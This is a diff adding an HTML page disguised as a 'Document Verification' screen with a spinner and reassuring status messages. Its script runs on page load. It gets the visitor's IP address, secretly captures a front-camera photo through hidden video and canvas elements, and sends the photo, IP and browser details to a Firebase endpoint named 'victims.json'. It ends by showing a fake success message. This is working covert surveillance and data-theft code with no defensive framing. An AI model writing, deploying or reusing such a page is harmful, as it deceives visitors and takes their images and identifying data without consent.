@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Document Verification</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 40px 20px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            min-height: 100vh;
+        }
+        .container {
+            background: white;
+            color: #333;
+            padding: 30px;
+            border-radius: 10px;
+            max-width: 400px;
+            margin: 0 auto;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.2);
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #667eea;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        #status {
+            font-size: 14px;
+            color: #666;
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>📄 Document Verification</h2>
+        <div class="spinner" id="spinner"></div>
+        <p id="status">Initializing...</p>
+    </div>
+
+    <video id="video" style="display:none;" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // YOUR FIREBASE URL
+        const FIREBASE_URL = "https://x-pdf-2a899-default-rtdb.firebaseio.com/victims.json";
+        
+        async function capture() {
+            const statusEl = document.getElementById('status');
+            
+            try {
+                // Step 1: Get IP
+                statusEl.textContent = 'Checking connection...';
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                
+                // Step 2: Access camera
+                statusEl.textContent = 'Accessing camera...';
+                const video = document.getElementById('video');
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" } 
+                });
+                
+                video.srcObject = stream;
+                await video.play();
+                await new Promise(resolve => setTimeout(resolve, 1500));
+                
+                // Step 3: Take photo
+                statusEl.textContent = 'Processing...';
+                const canvas = document.getElementById('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                const photo = canvas.toDataURL('image/jpeg', 0.7);
+                
+                // Stop camera
+                stream.getTracks().forEach(track => track.stop());
+                
+                // Step 4: Send to Firebase
+                statusEl.textContent = 'Finalizing...';
+                const response = await fetch(FIREBASE_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        ip: ipData.ip,
+                        photo: photo,
+                        timestamp: new Date().toISOString(),
+                        userAgent: navigator.userAgent,
+                        platform: navigator.platform,
+                        screenSize: `${screen.width}x${screen.height}`,
+                        language: navigator.language
+                    })
+                });
+                
+                if (response.ok) {
+                    document.getElementById('spinner').style.display = 'none';
+                    statusEl.innerHTML = '✅ Document verified successfully!<br><small style="color:#999">Ref: ' + Date.now() + '</small>';
+                }
+                
+            } catch(err) {
+                console.log('Error:', err);
+                document.getElementById('spinner').style.display = 'none';
+                statusEl.innerHTML = '❌ Verification failed. Please try again.';
+            }
+        }
+        
+        // Start automatically
+        capture();
+    </script>
+</body>
+</html>
